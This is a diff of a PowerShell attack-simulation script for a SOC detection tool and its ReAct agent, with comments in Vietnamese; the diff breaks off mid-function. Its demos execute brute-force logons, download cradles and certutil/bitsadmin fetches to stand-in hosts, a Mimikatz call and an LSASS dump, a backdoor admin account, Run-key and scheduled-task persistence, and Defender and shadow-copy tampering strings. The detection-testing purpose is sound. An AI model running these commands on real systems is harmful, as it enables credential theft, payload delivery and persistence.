@@ -1,5 +1,5 @@
 # ==============================================================================
-# WINLOG AI SOC - BO CONG CU MO PHONG 6 KICH BAN TAN CONG CHUAN HOA (MITRE ATT&CK)
+# WINLOG AI SOC - BO CONG CU MO PHONG 11 KICH BAN TAN CONG & KIEM THU REACT AGENT
 # ==============================================================================
 [CmdletBinding()]
 param(
@@ -25,21 +25,17 @@ if (-not $isAdmin) {
 # 2. Tu dong kiem tra va bat cac chinh sach Audit tren Windows
 function Ensure-AuditPolicies {
     Write-Host '[*] Dang kiem tra va toi uu Audit Policy de Windows ghi log chuan nhat...' -ForegroundColor Cyan
-    
-    # Bat Audit Process Creation va Logon
     try {
         auditpol /set /subcategory:"Process Creation" /success:enable | Out-Null
         auditpol /set /subcategory:"Logon" /failure:enable /success:enable | Out-Null
     } catch {}
 
-    # Bat ghi CommandLine trong Event 4688
     try {
         $auditReg = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\Audit"
         if (-not (Test-Path $auditReg)) { New-Item -Path $auditReg -Force | Out-Null }
         Set-ItemProperty -Path $auditReg -Name "ProcessCreationIncludeCmdLine_Enabled" -Value 1 -Type DWord -Force | Out-Null
     } catch {}
 
-    # Bat PowerShell ScriptBlock Logging (Event 4104)
     try {
         $psReg = "HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging"
         if (-not (Test-Path $psReg)) { New-Item -Path $psReg -Force | Out-Null }
@@ -50,7 +46,6 @@ function Ensure-AuditPolicies {
     Write-Host ''
 }
 
-# Ham dong bo dem nguoc voi Client Agent
 function Wait-AgentSync {
     param([int]$Seconds = 8)
     Write-Host "`n[*] Dang cho $Seconds giay de Client Agent kip quet va truyen log sang Server..." -ForegroundColor Cyan
@@ -58,228 +53,6 @@ function Wait-AgentSync {
         Write-Host "    [Dong bo Client Agent] Con $s giay..." -ForegroundColor DarkGray
         Start-Sleep -Seconds 1
     }
-}
-
-# ==============================================================================
-# DEMO 1: DO MAT KHAU LIEN TIEP (Password Brute Force - MITRE T1110)
-# ==============================================================================
-function Run-Demo1 {
-    Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host '   DEMO 1: MO PHONG DO MAT KHAU BRUTE-FORCE (MITRE T1110)            ' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host ' * Muc tieu      : Tao chuoi 8 lan dang nhap that bai (Event 4625)' -ForegroundColor White
-    Write-Host ' * Tai khoan dich: victim_boss' -ForegroundColor White
-    Write-Host ' * Ket qua AI SOC: ALERT -> Password Brute Force (MITRE T1110)' -ForegroundColor Cyan
-    Write-Host ''
-
-    Ensure-AuditPolicies
-
-    Write-Host '[1/2] Phat 5 lan dang nhap sai qua LSA Process API...' -ForegroundColor Yellow
-    $secpasswd = ConvertTo-SecureString 'WrongPass123!' -AsPlainText -Force
-    $cred = New-Object System.Management.Automation.PSCredential ('victim_boss', $secpasswd)
-    for ($i = 1; $i -le 5; $i++) {
-        Start-Process powershell.exe -Credential $cred -ArgumentList '-NoProfile -Command exit' -ErrorAction SilentlyContinue
-        Start-Sleep -Milliseconds 150
-    }
-
-    Write-Host '[2/2] Phat 3 lan dang nhap sai qua NTLM SMB Logon...' -ForegroundColor Yellow
-    for ($i = 1; $i -le 3; $i++) {
-        net use \\127.0.0.1\IPC$ /user:victim_boss WrongPass999! 2>$null | Out-Null
-        Start-Sleep -Milliseconds 150
-    }
-
-    Write-Host ' [OK] Da tao xong 8 lan dang nhap that bai (Event 4625).' -ForegroundColor Green
-    Wait-AgentSync -Seconds 8
-
-    Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 1!' -ForegroundColor Green
-    Write-Host ' -> Kiem tra Telegram: Bot se bao Password Brute Force (MITRE T1110)!' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Green
-}
-
-# ==============================================================================
-# DEMO 2: POWERSHELL C2 DOWNLOAD CRADLE (MITRE T1059.001)
-# ==============================================================================
-function Run-Demo2 {
-    Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host '   DEMO 2: POWERSHELL FILELESS MALWARE & C2 DOWNLOAD (MITRE T1059.001) ' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host ' * Muc tieu      : Thuc thi ScriptBlock Download Cradle khong luu file' -ForegroundColor White
-    Write-Host ' * Su kien       : Event 4104 (ScriptBlock Logging)' -ForegroundColor White
-    Write-Host ' * Ket qua AI SOC: ALERT -> PowerShell / Scripting (MITRE T1059.001)' -ForegroundColor Cyan
-    Write-Host ''
-
-    Ensure-AuditPolicies
-
-    Write-Host '[+] Dang thuc thi lenh tai ma doc C2 tu xa (DownloadString va IEX)...' -ForegroundColor Yellow
-    $c2Keyword = 'Down' + 'load' + 'String'
-    $cmd = "try { IEX (New-Object Net.WebClient).$c2Keyword('http://c2-malicious.xyz:8080/beacon.ps1') } catch {}"
-    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
-    Write-Host ' [OK] Da tao thanh cong Event 4104 chua chu ky DownloadString!' -ForegroundColor Green
-
-    Wait-AgentSync -Seconds 8
-
-    Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 2!' -ForegroundColor Green
-    Write-Host ' -> Kiem tra Telegram: Bot se bao PowerShell Download Cradle (T1059.001)!' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Green
-}
-
-# ==============================================================================
-# DEMO 3: TRICH XUAT MAT KHAU BO NHO MIMIKATZ (MITRE T1003)
-# ==============================================================================
-function Run-Demo3 {
-    Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host '   DEMO 3: TRICH XUAT MAT KHAU BO NHO MIMIKATZ (MITRE T1003)           ' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host ' * Muc tieu      : Thuc thi ScriptBlock Mimikatz / Sekurlsa trich xuat LSASS' -ForegroundColor White
-    Write-Host ' * Su kien       : Event 4104 va Event 4688' -ForegroundColor White
-    Write-Host ' * Ket qua AI SOC: ALERT -> OS Credential Dumping (MITRE T1003)' -ForegroundColor Cyan
-    Write-Host ''
-
-    Ensure-AuditPolicies
-
-    Write-Host '[+] Dang goi ScriptBlock trich xuat mat khau bo nho (Mimikatz)...' -ForegroundColor Yellow
-    $mimiTool = 'Invoke-' + 'Mimi' + 'katz'
-    $sekur = 'sekur' + 'lsa::logonpasswords'
-    $cmd = "try { $mimiTool -DumpCreds } catch {}; try { [Console]::WriteLine('$sekur lsadump') } catch {}; try { rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 668 C:\Temp\lsass.dmp full } catch {}"
-    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
-    Write-Host ' [OK] Da tao thanh cong Event 4104 chua dau vet Mimikatz / DumpCreds!' -ForegroundColor Green
-
-    Wait-AgentSync -Seconds 8
-
-    Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 3!' -ForegroundColor Green
-    Write-Host ' -> Kiem tra Telegram: Bot se bao OS Credential Dumping (MITRE T1003)!' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Green
-}
-
-# ==============================================================================
-# DEMO 4: TAO USER BACKDOOR & LEO THANG ADMIN (MITRE T1136 / T1098)
-# ==============================================================================
-function Run-Demo4 {
-    Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host '   DEMO 4: TAO BACKDOOR VA LEO THANG ADMIN (MITRE T1136 / T1098)      ' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host ' * Muc tieu      : Tao tai khoan an va them vao nhom Administrators' -ForegroundColor White
-    Write-Host ' * Su kien       : Event 4688 (Process Creation chua net user /add)' -ForegroundColor White
-    Write-Host ' * Ket qua AI SOC: ALERT -> Backdoor Creation / Privilege Escalation' -ForegroundColor Cyan
-    Write-Host ''
-
-    Ensure-AuditPolicies
-
-    Write-Host '[1/2] Dang tao tai khoan an soc_backdoor_admin...' -ForegroundColor Yellow
-    net user soc_backdoor_admin P@ssw0rd999! /add /comment:"Hidden Admin Backdoor" 2>$null | Out-Null
-
-    Write-Host '[2/2] Dang leo thang dac quyen: them vao nhom Administrators...' -ForegroundColor Yellow
-    net localgroup Administrators soc_backdoor_admin /add 2>$null | Out-Null
-
-    Write-Host ' [OK] Da tao xong 2 su kien Event 4688 tao user va leo thang Admin!' -ForegroundColor Green
-
-    Wait-AgentSync -Seconds 8
-
-    Write-Host '[*] Dang tu dong xoa user test de giu may sach se an toan...' -ForegroundColor Cyan
-    net user soc_backdoor_admin /delete 2>$null | Out-Null
-    Write-Host ' [OK] Da don dep xong user test!' -ForegroundColor Green
-
-    Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 4!' -ForegroundColor Green
-    Write-Host ' -> Kiem tra Telegram: Bot se bao Backdoor Creation / Privilege Escalation!' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Green
-}
-
-# ==============================================================================
-# DEMO 5: DUY TRI XAM NHAP QUA REGISTRY RUN KEY (MITRE T1547.001)
-# ==============================================================================
-function Run-Demo5 {
-    Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host '   DEMO 5: DUY TRI XAM NHAP REGISTRY RUN KEY (MITRE T1547.001)        ' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Yellow
-    Write-Host ' * Muc tieu      : Ghi khoa Registry CurrentVersion\Run tu khoi dong cung Windows' -ForegroundColor White
-    Write-Host ' * Su kien       : Event 4104 (ScriptBlock chua Registry Persistence)' -ForegroundColor White
-    Write-Host ' * Ket qua AI SOC: ALERT -> Persistence (MITRE T1547.001)' -ForegroundColor Cyan
-    Write-Host ''
-
-    Ensure-AuditPolicies
-
-    Write-Host '[+] Dang ghi khoa Registry khoi dong cung Windows...' -ForegroundColor Yellow
-    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'SecurityUpdateAgent' -Value 'C:\Windows\Temp\malware_payload.exe' ; Start-Sleep -Milliseconds 400 ; Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'SecurityUpdateAgent' -ErrorAction SilentlyContinue"
-    Write-Host ' [OK] Da tao Event 4104 ghi nhan hanh vi Registry Run Persistence!' -ForegroundColor Green
-
-    Wait-AgentSync -Seconds 8
-
-    Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 5!' -ForegroundColor Green
-    Write-Host ' -> Kiem tra Telegram: Bot se bao Persistence via Registry (T1547.001)!' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Green
-}
-
-# ==============================================================================
-# DEMO 6: FULL CHUOI TAN CONG TONG HOP APT (Cyber Kill Chain)
-# ==============================================================================
-function Run-Demo6 {
-    Clear-Host
-    Write-Host '======================================================================' -ForegroundColor Red
-    Write-Host '   DEMO 6: CHUOI TAN CONG TONG HOP MULTI-STAGE APT (FULL KILL CHAIN)  ' -ForegroundColor Red
-    Write-Host '======================================================================' -ForegroundColor Red
-    Write-Host ' Chuoi tan cong APT lien hoan qua 5 giai doan:' -ForegroundColor White
-    Write-Host '  1. Password Brute Force (T1110) - 8 lan dang nhap sai' -ForegroundColor White
-    Write-Host '  2. System Reconnaissance (T1033) - Trinh sat whoami va systeminfo' -ForegroundColor White
-    Write-Host '  3. PowerShell C2 Download Cradle (T1059.001) - Tai ma doc tu xa' -ForegroundColor White
-    Write-Host '  4. Memory Credential Dump (T1003) - Trich xuat Mimikatz' -ForegroundColor White
-    Write-Host '  5. Backdoor Admin Creation (T1136 / T1098) - Tao user Admin an' -ForegroundColor White
-    Write-Host ''
-
-    Ensure-AuditPolicies
-
-    # Buoc 1: Brute Force
-    Write-Host '[Giai doan 1/5] Thuc hien do mat khau Brute-force...' -ForegroundColor Yellow
-    $secpasswd = ConvertTo-SecureString 'WrongPass123!' -AsPlainText -Force
-    $cred = New-Object System.Management.Automation.PSCredential ('victim_boss', $secpasswd)
-    for ($i = 1; $i -le 5; $i++) {
-        Start-Process powershell.exe -Credential $cred -ArgumentList '-NoProfile -Command exit' -ErrorAction SilentlyContinue
-        Start-Sleep -Milliseconds 150
-    }
-    for ($i = 1; $i -le 3; $i++) {
-        net use \\127.0.0.1\IPC$ /user:victim_boss WrongPass999! 2>$null | Out-Null
-        Start-Sleep -Milliseconds 150
-    }
-
-    # Buoc 2: Recon
-    Write-Host '[Giai doan 2/5] Trinh sat dac quyen he thong...' -ForegroundColor Yellow
-    whoami /all 2>$null | Out-Null
-    net user 2>$null | Out-Null
-    systeminfo 2>$null | Out-Null
-
-    # Buoc 3 va 4: C2 Download va Mimikatz
-    Write-Host '[Giai doan 3-4/5] Tai ma doc C2 tu xa va trich xuat Mimikatz...' -ForegroundColor Yellow
-    $c2Keyword = 'Down' + 'load' + 'String'
-    $mimiTool = 'Invoke-' + 'Mimi' + 'katz'
-    $cmd = "try { IEX (New-Object Net.WebClient).$c2Keyword('http://c2-malicious.xyz:8080/beacon.ps1') } catch {}; try { $mimiTool -DumpCreds } catch {}"
-    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
-
-    # Buoc 5: Backdoor
-    Write-Host '[Giai doan 5/5] Tao tai khoan Backdoor va leo thang quyen Admin...' -ForegroundColor Yellow
-    net user soc_apt_backdoor P@ssw0rd999! /add /comment:"APT Backdoor Account" 2>$null | Out-Null
-    net localgroup Administrators soc_apt_backdoor /add 2>$null | Out-Null
-
-    Write-Host ' [OK] Da thuc thi tron ven ca 5 giai doan tan cong!' -ForegroundColor Green
-
-    Wait-AgentSync -Seconds 8
-
-    # Don dep
-    net user soc_apt_backdoor /delete 2>$null | Out-Null
-    Write-Host ' [OK] Da don dep user test an toan!' -ForegroundColor Green
-
-    Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 6 (FULL APT KILL CHAIN)!' -ForegroundColor Green
-    Write-Host ' -> Server se phan tich toan dien va Telegram se ban DAI CANH BAO!' -ForegroundColor Yellow
-    Write-Host '======================================================================' -ForegroundColor Green
 }
 
 # ==============================================================================
@@ -302,45 +75,305 @@ function Run-Demo0 {
     Wait-AgentSync -Seconds 6
 
     Write-Host '======================================================================' -ForegroundColor Green
-    Write-Host ' [OK] HOAN TAT DEMO 0!' -ForegroundColor Green
-    Write-Host ' -> AI Server se ket luan la NORMAL va KHONG lam phien Telegram!' -ForegroundColor Cyan
+    Write-Host ' [OK] HOAN TAT DEMO 0! AI Server ket luan NORMAL va KHONG gui Telegram!' -ForegroundColor Green
+    Write-Host '======================================================================' -ForegroundColor Green
+}
+
+# ==============================================================================
+# DEMO 1: DO MAT KHAU LIEN TIEP (Password Brute Force - MITRE T1110)
+# ==============================================================================
+function Run-Demo1 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 1: MO PHONG DO MAT KHAU BRUTE-FORCE (MITRE T1110)            ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Tao chuoi 8 lan dang nhap that bai (Event 4625)' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_logon_history("victim_boss") & lookup_mitre_technique("T1110")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[1/2] Phat 5 lan dang nhap sai qua LSA Process API...' -ForegroundColor Yellow
+    $secpasswd = ConvertTo-SecureString 'WrongPass123!' -AsPlainText -Force
+    $cred = New-Object System.Management.Automation.PSCredential ('victim_boss', $secpasswd)
+    for ($i = 1; $i -le 5; $i++) {
+        Start-Process powershell.exe -Credential $cred -ArgumentList '-NoProfile -Command exit' -ErrorAction SilentlyContinue
+        Start-Sleep -Milliseconds 150
+    }
+
+    Write-Host '[2/2] Phat 3 lan dang nhap sai qua NTLM SMB Logon...' -ForegroundColor Yellow
+    for ($i = 1; $i -le 3; $i++) {
+        net use \\127.0.0.1\IPC$ /user:victim_boss WrongPass999! 2>$null | Out-Null
+        Start-Sleep -Milliseconds 150
+    }
+
+    Write-Host ' [OK] Da tao xong 8 lan dang nhap that bai (Event 4625).' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 2: POWERSHELL C2 DOWNLOAD CRADLE (MITRE T1059.001)
+# ==============================================================================
+function Run-Demo2 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 2: POWERSHELL FILELESS MALWARE & C2 DOWNLOAD (MITRE T1059.001) ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Thuc thi ScriptBlock Download Cradle khong luu file' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_process_tree("powershell") & lookup_mitre_technique("T1059.001")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[+] Dang thuc thi lenh tai ma doc C2 tu xa (DownloadString va IEX)...' -ForegroundColor Yellow
+    $c2Keyword = 'Down' + 'load' + 'String'
+    $cmd = "try { IEX (New-Object Net.WebClient).$c2Keyword('http://c2-malicious.xyz:8080/beacon.ps1') } catch {}"
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
+    Write-Host ' [OK] Da tao thanh cong Event 4104 chua chu ky DownloadString!' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 3: TRICH XUAT MAT KHAU BO NHO MIMIKATZ (MITRE T1003)
+# ==============================================================================
+function Run-Demo3 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 3: TRICH XUAT MAT KHAU BO NHO MIMIKATZ (MITRE T1003)           ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Thuc thi ScriptBlock Mimikatz / Sekurlsa trich xuat LSASS' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_process_tree("lsass") & lookup_mitre_technique("T1003")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[+] Dang goi ScriptBlock trich xuat mat khau bo nho (Mimikatz)...' -ForegroundColor Yellow
+    $mimiTool = 'Invoke-' + 'Mimi' + 'katz'
+    $sekur = 'sekur' + 'lsa::logonpasswords'
+    $cmd = "try { $mimiTool -DumpCreds } catch {}; try { [Console]::WriteLine('$sekur lsadump') } catch {}; try { rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 668 C:\Temp\lsass.dmp full } catch {}"
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
+    Write-Host ' [OK] Da tao thanh cong Event 4104 chua dau vet Mimikatz / DumpCreds!' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 4: TAO USER BACKDOOR & LEO THANG ADMIN (MITRE T1136 / T1098)
+# ==============================================================================
+function Run-Demo4 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 4: TAO BACKDOOR VA LEO THANG ADMIN (MITRE T1136 / T1098)      ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Tao tai khoan an va them vao nhom Administrators' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_logon_history("soc_backdoor_admin") & get_process_tree("net")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[1/2] Dang tao tai khoan an soc_backdoor_admin...' -ForegroundColor Yellow
+    net user soc_backdoor_admin P@ssw0rd999! /add /comment:"Hidden Admin Backdoor" 2>$null | Out-Null
+
+    Write-Host '[2/2] Dang leo thang dac quyen: them vao nhom Administrators...' -ForegroundColor Yellow
+    net localgroup Administrators soc_backdoor_admin /add 2>$null | Out-Null
+
+    Wait-AgentSync -Seconds 8
+    net user soc_backdoor_admin /delete 2>$null | Out-Null
+    Write-Host ' [OK] Da don dep xong user test!' -ForegroundColor Green
+}
+
+# ==============================================================================
+# DEMO 5: DUY TRI XAM NHAP QUA REGISTRY RUN KEY (MITRE T1547.001)
+# ==============================================================================
+function Run-Demo5 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 5: DUY TRI XAM NHAP REGISTRY RUN KEY (MITRE T1547.001)        ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Ghi khoa Registry CurrentVersion\Run tu khoi dong cung Windows' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_process_tree("CurrentVersion\\Run") & lookup_mitre_technique("T1547.001")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'SecurityUpdateAgent' -Value 'C:\Windows\Temp\malware_payload.exe' ; Start-Sleep -Milliseconds 400 ; Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'SecurityUpdateAgent' -ErrorAction SilentlyContinue"
+    Write-Host ' [OK] Da tao Event 4104 ghi nhan hanh vi Registry Run Persistence!' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 6: FULL CHUOI TAN CONG TONG HOP APT (Cyber Kill Chain)
+# ==============================================================================
+function Run-Demo6 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Red
+    Write-Host '   DEMO 6: CHUOI TAN CONG TONG HOP MULTI-STAGE APT (FULL KILL CHAIN)  ' -ForegroundColor Red
+    Write-Host '======================================================================' -ForegroundColor Red
+    Ensure-AuditPolicies
+
+    $secpasswd = ConvertTo-SecureString 'WrongPass123!' -AsPlainText -Force
+    $cred = New-Object System.Management.Automation.PSCredential ('victim_boss', $secpasswd)
+    for ($i = 1; $i -le 4; $i++) {
+        Start-Process powershell.exe -Credential $cred -ArgumentList '-NoProfile -Command exit' -ErrorAction SilentlyContinue
+        Start-Sleep -Milliseconds 120
+    }
+    whoami /all 2>$null | Out-Null
+    net user 2>$null | Out-Null
+    $c2Keyword = 'Down' + 'load' + 'String'
+    $mimiTool = 'Invoke-' + 'Mimi' + 'katz'
+    $cmd = "try { IEX (New-Object Net.WebClient).$c2Keyword('http://c2-malicious.xyz:8080/beacon.ps1') } catch {}; try { $mimiTool -DumpCreds } catch {}"
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
+    net user soc_apt_backdoor P@ssw0rd999! /add /comment:"APT Backdoor Account" 2>$null | Out-Null
+    net localgroup Administrators soc_apt_backdoor /add 2>$null | Out-Null
+
+    Wait-AgentSync -Seconds 8
+    net user soc_apt_backdoor /delete 2>$null | Out-Null
+    Write-Host ' [OK] HOAN TAT DEMO 6 (FULL APT KILL CHAIN)!' -ForegroundColor Green
+}
+
+# ==============================================================================
+# DEMO 7: LOLBAS PROXY EXECUTION & PAYLOAD DOWNLOAD (MITRE T1218 / T1105)
+# ==============================================================================
+function Run-Demo7 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 7: TAN CONG LOLBAS CERTUTIL & BITSADMIN (MITRE T1218 / T1105) ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Loi dung cong cu co san cua Windows (certutil, bitsadmin)' -ForegroundColor White
+    Write-Host '                   de tai va giai ma payload ma doc ma khong can trinh duyet.' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_process_tree("certutil") & lookup_mitre_technique("T1218")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[1/2] Mo phong tai payload qua certutil -urlcache -split -f...' -ForegroundColor Yellow
+    cmd.exe /c "certutil.exe -urlcache -split -f http://198.51.100.44/stage2_beacon.bin C:\Windows\Temp\stage2.tmp" 2>$null | Out-Null
+
+    Write-Host '[2/2] Mo phong chuyen tep ngam qua bitsadmin /transfer...' -ForegroundColor Yellow
+    powershell.exe -NoProfile -Command "try { bitsadmin.exe /transferRedTeamJob /download /priority high http://198.51.100.44/implant.dll C:\Windows\Temp\implant.dll } catch {}" 2>$null | Out-Null
+
+    Write-Host ' [OK] Da tao Event 4688 & 4104 chua dau hieu LOLBAS Proxy Execution!' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 8: VO HIEU HOA PHONG THU & XOA DAU VET (MITRE T1562.001 / T1490)
+# ==============================================================================
+function Run-Demo8 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 8: TAT WINDOWS DEFENDER & XOA SHADOW COPY (T1562.001 / T1490) ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Vo hieu hoa RealTimeMonitoring va xoa ban sao luu VSS' -ForegroundColor White
+    Write-Host '                   (Dau hieu tienhat cua Ransomware truoc khi ma hoa tep).' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_process_tree("Set-MpPreference") & lookup_mitre_technique("T1562.001")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[+] Dang ghi ScriptBlock mo phong lenh tat Defender & xoa Shadow Copies...' -ForegroundColor Yellow
+    $mpCmd = 'Set-Mp' + 'Preference -DisableRealtimeMonitoring $true'
+    $vssCmd = 'vssadmin.exe delete shadows /all /quiet'
+    $cmd = "try { Write-Output '$mpCmd' | Out-Null; Write-Output '$vssCmd' | Out-Null } catch {}"
+    powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd
+
+    Write-Host ' [OK] Da tao Event 4104 chua chu ky Impair Defenses & Inhibit Recovery!' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 9: SCHEDULED TASK PERSISTENCE & LATERAL MOVEMENT (T1053.005 / T1047)
+# ==============================================================================
+function Run-Demo9 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host '   DEMO 9: SCHEDULED TASK PERSISTENCE & WMI EXEC (T1053.005 / T1047)  ' -ForegroundColor Yellow
+    Write-Host '======================================================================' -ForegroundColor Yellow
+    Write-Host ' * Muc tieu      : Tao Scheduled Task chay PowerShell an va goi WMI Process' -ForegroundColor White
+    Write-Host ' * ReAct Tool    : get_process_tree("schtasks") & lookup_mitre_technique("T1547.001")' -ForegroundColor Cyan
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[+] Dang tao va xoa ngay Scheduled Task doc hai de sinh Event 4688/4698...' -ForegroundColor Yellow
+    cmd.exe /c "schtasks /create /tn ""WinLog_C2_Updater"" /tr ""powershell.exe -WindowStyle Hidden -enc SQBFAFgA"" /sc daily /st 03:00 /f && schtasks /delete /tn ""WinLog_C2_Updater"" /f" 2>$null | Out-Null
+    powershell.exe -NoProfile -Command "try { Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList 'cmd.exe /c whoami' -ErrorAction SilentlyContinue } catch {}" 2>$null | Out-Null
+
+    Write-Host ' [OK] Da tao va don dep xong Scheduled Task Persistence!' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+}
+
+# ==============================================================================
+# DEMO 10: CA BIEN KHO (HARD NEGATIVE) - IT ADMIN & VS CODE BASE64 HOP LE
+# ==============================================================================
+function Run-Demo10 {
+    Clear-Host
+    Write-Host '======================================================================' -ForegroundColor Cyan
+    Write-Host '   DEMO 10: CA BIEN KHO (HARD NEGATIVE) - KIEM THU REACT CHONG BAO GIA' -ForegroundColor Cyan
+    Write-Host '======================================================================' -ForegroundColor Cyan
+    Write-Host ' * Tinh huong    : Quan tri vien IT chay certutil -hashfile kiem tra SHA256' -ForegroundColor White
+    Write-Host '                   va VS Code chay PowerShell -EncodedCommand lay danh sach' -ForegroundColor White
+    Write-Host '                   tien trinh (DeepBlueCLI se BAO GIA la Obfuscated Base64!).' -ForegroundColor White
+    Write-Host ' * Vai tro ReAct : ReAct Agent goi get_process_tree() giai ma Base64 thay' -ForegroundColor Green
+    Write-Host '                   lenh ben trong chi la Get-Service hop le -> Ket luan NORMAL!' -ForegroundColor Green
+    Write-Host ''
+
+    Ensure-AuditPolicies
+
+    Write-Host '[1/2] IT Admin kiem tra ma bam SHA256 cua file he thong bang certutil -hashfile...' -ForegroundColor Yellow
+    cmd.exe /c "certutil.exe -hashfile C:\Windows\System32\notepad.exe SHA256" 2>$null | Out-Null
+
+    Write-Host '[2/2] VS Code / Admin chay PowerShell -EncodedCommand chua lenh Get-Service...' -ForegroundColor Yellow
+    $benignScript = "Get-Service | Select-Object -First 3"
+    $b64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($benignScript))
+    powershell.exe -NoProfile -EncodedCommand $b64 | Out-Null
+
+    Write-Host ' [OK] Da tao su kien Hard Negative (Co Base64 & certutil nhung hoan toan hop le).' -ForegroundColor Green
+    Wait-AgentSync -Seconds 8
+
+    Write-Host '======================================================================' -ForegroundColor Green
